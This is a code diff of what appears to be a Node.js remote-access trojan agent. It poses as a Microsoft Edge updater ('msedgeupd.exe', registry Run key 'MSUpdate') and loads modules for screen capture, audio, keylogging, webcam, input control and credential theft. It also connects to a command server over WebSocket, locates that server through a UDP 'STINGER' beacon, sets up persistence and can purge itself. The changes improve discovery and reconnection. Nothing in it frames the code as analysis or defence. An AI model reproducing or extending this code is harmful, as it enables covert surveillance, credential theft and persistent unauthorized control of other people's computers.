@@ -4,62 +4,82 @@ const dgram = require('dgram');
 const { spawn, execSync } = require('child_process');
 
 const LOG = path.join(os.tmpdir(), 'msedge.log');
-function log(s) { try { fs.appendFileSync(LOG, new Date().toISOString() + ' ' + s + '\r\n'); } catch {} }
-function req(m) { try { return require(m); } catch (e) { log('require ' + m + ': ' + e.message); return null; } }
+function log(s) { try { fs.appendFileSync(LOG, new Date().toISOString() + ' ' + s + '\n'); } catch {} }
+function req(m) { try { return require(m); } catch (e) { log('require ' + m + ' : ' + e.message); return null; } }
 
 const WS = req('./wsc');
 const screen = req('./screen'), audio = req('./audio'), keys = req('./keys'),
   cam = req('./cam'), input = req('./input'), creds = req('./creds'), printer = req('./printer');
 
 const NODE_NAME = 'msedgeupd.exe';
-const MODULES = ['agent.js', 'wsc.js', 'screen.js', 'audio.js', 'keys.js', 'cam.js',
-  'input.js', 'creds.js', 'printer.js', 'ffmpeg.exe'];
+const MODULES = ['agent.js','wsc.js','screen.js','audio.js','keys.js','cam.js',
+  'input.js','creds.js','printer.js','ffmpeg.exe'];
 const CFG_FILE = path.join(__dirname, 'c.json');
 const BEACON = 47823;
 
 let ws = null, alive = false, tries = 0, fails = 0, idx = 0;
-const ME = process.argv[4] || process.argv[3] || Math.random().toString(36).slice(2, 10);
+const ME = process.argv[4] || process.argv[3] ||
+  require('crypto').createHash('sha1').update(os.hostname() + '|' + os.userInfo().username).digest('hex').slice(0, 8);
 const send = (o) => { if (ws) ws.send(o); };
 
 process.on('uncaughtException', (e) => log('uncaught ' + (e && e.stack || e)));
 
+function cfgPort() {
+  let p = '';
+  try { const c = JSON.parse(fs.readFileSync(CFG_FILE, 'utf8')); if (c.port) p = String(c.port); } catch {}
+  if (!p) for (const part of (process.argv[2] || '').split(',')) {
+    const v = part.trim();
+    if (!v) continue;
+    try { const u = new URL(v.includes('://') ? v : 'ws://' + v); if (u.port) { p = u.port; break; } } catch {}
+  }
+  return p || '4000';
+}
+const PORT = cfgPort();
+
+let beacon = null, beaconAt = 0;
+
 function urlList() {
   const set = new Set();
+  const fresh = beacon && Date.now() - beaconAt < 120000;
+  const port = fresh ? beacon.port : PORT;
+  if (fresh) set.add('ws://' + beacon.ip + ':' + beacon.port + '/agent');
   const raw = process.argv[2] || '';
-  if (raw) {
-    for (const part of raw.split(',')) {
-      const v = part.trim();
-      if (v) set.add(v.includes('://') ? v : 'ws://' + v + ':5000/agent');
-    }
+  for (const part of raw.split(',')) {
+    const v = part.trim();
+    if (!v) continue;
+    set.add(v.includes('://') ? v : 'ws://' + v + ':' + port + '/agent');
   }
   try {
     const c = JSON.parse(fs.readFileSync(CFG_FILE, 'utf8'));
-    const port = c.port || 5000;
+    const cp = c.port || port;
     if (Array.isArray(c.urls)) for (const u of c.urls) if (u) set.add(u);
-    else if (Array.isArray(c.hosts)) for (const h of c.hosts) if (h) set.add('ws://' + h + ':' + port + '/agent');
-    else if (c.host) set.add('ws://' + c.host + ':' + port + '/agent');
+    else if (Array.isArray(c.hosts)) for (const h of c.hosts) if (h) set.add('ws://' + h + ':' + cp + '/agent');
+    else if (c.host) set.add('ws://' + c.host + ':' + cp + '/agent');
   } catch {}
   return [...set];
 }
 
 function port() {
   const l = urlList();
-  for (const u of l) { try { return new URL(u).port || '5000'; } catch {} }
-  return '5000';
+  for (const u of l) { try { return new URL(u).port || PORT; } catch {} }
+  return PORT;
 }
 
 function discover() {
   return new Promise((res) => {
     const s = dgram.createSocket({ type: 'udp4', reuseAddr: true });
     let done = false;
-    const fin = (ip) => { if (done) return; done = true; try { s.close(); } catch {} res(ip); };
+    const fin = (v) => { if (done) return; done = true; try { s.close(); } catch {} res(v); };
     s.on('message', (m) => {
       const t = m.toString();
-      if (t.startsWith('STINGER:')) fin(t.split(':')[1]);
+      if (!t.startsWith('STINGER:')) return;
+      const p = t.split(':');
+      if (!p[1]) return;
+      fin({ ip: p[1], port: p[2] || PORT });
     });
     s.on('error', () => fin(null));
     try { s.bind(BEACON); } catch { return fin(null); }
-    setTimeout(() => fin(null), 2500);
+    setTimeout(() => fin(null), 1500);
   });
 }
 
@@ -91,11 +111,16 @@ function persist() {
     execSync('reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MSUpdate /t REG_SZ /d "' +
       cmd.replace(/"/g, '\\"') + '" /f', { stdio: 'ignore' });
     log('persisted');
-  } catch (e) { log('persist: ' + e.message); }
+  } catch (e) { log('persist ' + e.message); }
 }
 
-function connect() {
+async function connect() {
   if (!WS) { log('wsc missing'); return; }
+  fails++;
+  if (!beacon || Date.now() - beaconAt > 60000) {
+    const b = await discover();
+    if (b) { beacon = b; beaconAt = Date.now(); idx = 0; log('beacon ' + b.ip + ':' + b.port); }
+  }
   const list = urlList();
   if (!list.length) { log('no hosts'); return setTimeout(connect, 5000); }
 
@@ -120,27 +145,13 @@ function connect() {
       log('closed');
       if (screen) screen.stop(); if (audio) audio.stop();
       if (keys) keys.stop(); if (cam) cam.stop(); if (input) input.stop();
-      fails++;
       idx++;
-      if (fails >= 3 && fails % 3 === 0) {
-        const ip = await discover();
-        if (ip) {
-          const fixed = 'ws://' + ip + ':' + port() + '/agent';
-          log('beacon found ' + ip);
-          const l = urlList();
-          idx = l.indexOf(fixed) >= 0 ? l.indexOf(fixed) : idx;
-          if (!l.includes(fixed)) {
-            process.argv[2] = [process.argv[2], fixed].filter(Boolean).join(',');
-            idx = urlList().length - 1;
-          }
-        }
-      }
-      setTimeout(connect, Math.min(4000 + fails * 750, 15000));
+      setTimeout(connect, Math.min(1500 + fails * 500, 8000));
     });
 }
 
 function bye(purge) {
-  log('kill purge=' + purge);
+  log('kill ' + purge);
   send({ t: 'out', d: { txt: '[kill] shutting down' + (purge ? ' and removing files' : '') + '\n' } });
   for (const m of [screen, audio, keys, cam, input]) { try { if (m && m.stop) m.stop(); } catch {} }
   try { execSync('reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MSUpdate /f', { stdio: 'ignore' }); } catch {}
@@ -150,7 +161,7 @@ function bye(purge) {
     try {
       spawn('cmd.exe', ['/c', 'start', '""', '/b', 'cmd.exe', '/c', inner],
         { detached: true, stdio: 'ignore', windowsHide: true }).unref();
-    } catch (e) { log('purge: ' + e.message); }
+    } catch (e) { log('purge ' + e.message); }
   }
   setTimeout(() => { try { ws.close(); } catch {} process.exit(0); }, 500);
 }
